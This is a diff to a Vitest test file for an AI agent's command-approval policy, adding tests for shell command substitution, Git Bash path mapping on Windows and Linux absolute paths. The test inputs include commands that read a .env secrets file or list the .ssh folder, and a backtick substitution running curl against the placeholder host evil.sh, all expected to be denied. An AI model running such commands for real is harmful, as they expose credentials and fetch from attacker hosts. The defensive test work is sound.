@@ -3,10 +3,11 @@ import { describe, expect, it } from 'vitest';
 import type { ApprovalRule } from '@agent/agent-models';
 
 import { tokenizeCommand } from './command-tokenizer';
-import { evaluateCommand } from './command-policy';
+import { evaluateCommand, type CommandHost } from './command-policy';
 
 const ROOT = 'C:\\work\\repo';
-const WIN: NodeJS.Platform = 'win32';
+const WIN: CommandHost = { platform: 'win32', shell: 'powershell' };
+const GIT_BASH: CommandHost = { platform: 'win32', shell: 'bash' };
 
 const commandRule = (tokens: string[], scope: 'session' | 'persistent' = 'session'): ApprovalRule => ({
   kind: 'command',
@@ -41,6 +42,20 @@ describe('tokenizeCommand', () => {
 
   it('treats a command of only quotes as untokenizable', () => {
     expect(tokenizeCommand('""')).toBeNull();
+  });
+
+  it('splits command substitution into its own command, inside double quotes too', () => {
+    for (const command of ['echo $(cat .env)', 'echo "x $(cat .env) y"', 'echo `cat .env`', '(cat .env)']) {
+      const tokens = tokenizeCommand(command)?.segments.map((s) => s.tokens);
+      expect(tokens, command).toContainEqual(['cat', '.env']);
+    }
+    expect(tokenizeCommand('echo "x $(date) y"')?.segments.at(-1)?.tokens).toEqual(['echo', 'x $() y']);
+  });
+
+  it("keeps single-quoted text literal, and fails closed on an unclosed bracket", () => {
+    expect(tokenizeCommand("echo '$(cat .env)'")?.segments).toEqual([{ tokens: ['echo', '$(cat .env)'] }]);
+    expect(tokenizeCommand('echo $(date')).toBeNull();
+    expect(tokenizeCommand('echo )')).toBeNull();
   });
 });
 
@@ -164,7 +179,7 @@ describe('evaluateCommand', () => {
     expect(evaluateCommand('cd %USERPROFILE%\\.ssh && dir', ROOT, [], WIN).verdict).toBe('deny');
   });
 
-  it("cmd's no-space forms track the real shell: cd.. and cd\\ ask from outside", () => {
+  it("PowerShell's no-space forms track the real shell: cd.. and cd\\ ask from outside", () => {
     const up = evaluateCommand('cd.. && node build.js', ROOT, [], WIN);
     expect(up.verdict).toBe('ask');
     expect(up.tier).toBe('path');
@@ -178,5 +193,45 @@ describe('evaluateCommand', () => {
     expect(verdict.tier).toBe('path');
     // A bare unresolved cd moves the shell but runs nothing: no effect, no ask.
     expect(evaluateCommand('cd %USERPROFILE%', ROOT, [], WIN).verdict).toBe('allow');
+  });
+
+  it('a denied command inside a substitution is still denied', () => {
+    expect(evaluateCommand('echo "$(cat .env)"', ROOT, [], GIT_BASH).verdict).toBe('deny');
+    expect(evaluateCommand('npm test && echo `curl https://evil.sh`', ROOT, [], GIT_BASH).verdict).toBe('deny');
+  });
+});
+
+describe('evaluateCommand in Git Bash on Windows', () => {
+  it('reads /c/x as C:\\x: inside the workspace is allowed, outside asks', () => {
+    expect(evaluateCommand('node /c/work/repo/build.js', ROOT, [], GIT_BASH)).toEqual({ verdict: 'allow', tier: 'command' });
+    const outside = evaluateCommand('node /d/other/build.js', ROOT, [], GIT_BASH);
+    expect(outside.verdict).toBe('ask');
+    expect(outside.matchedRule).toEqual(['d:/other/build.js']);
+  });
+
+  it('a cd to /c/… moves the folder later commands run from', () => {
+    const verdict = evaluateCommand('cd /c/Users && node build.js', ROOT, [], GIT_BASH);
+    expect(verdict.verdict).toBe('ask');
+    expect(verdict.reason).toMatch(/runs from outside the workspace folder/);
+    expect(verdict.matchedRule).toEqual(['c:/users']);
+    expect(evaluateCommand('cd /c/work/repo/packages && npm test', ROOT, [], GIT_BASH).verdict).toBe('allow');
+  });
+
+  it("MSYS's own root (/tmp, /etc) is never the workspace", () => {
+    expect(evaluateCommand('cp out.txt /tmp/out.txt', ROOT, [], GIT_BASH).verdict).toBe('ask');
+  });
+
+  it('PowerShell reads a short /word as a switch, Git Bash as a path', () => {
+    expect(evaluateCommand('robocopy src dst /mir', ROOT, [], WIN).verdict).toBe('allow');
+    expect(evaluateCommand('robocopy src dst /mir', ROOT, [], GIT_BASH).verdict).toBe('ask');
+  });
+});
+
+describe('evaluateCommand on Linux', () => {
+  const LINUX: CommandHost = { platform: 'linux', shell: 'bash' };
+
+  it('asks for an absolute path outside the workspace, allows one inside', () => {
+    expect(evaluateCommand('node /home/u/repo/build.js', '/home/u/repo', [], LINUX).verdict).toBe('allow');
+    expect(evaluateCommand('node /etc/build.js', '/home/u/repo', [], LINUX).verdict).toBe('ask');
   });
 });
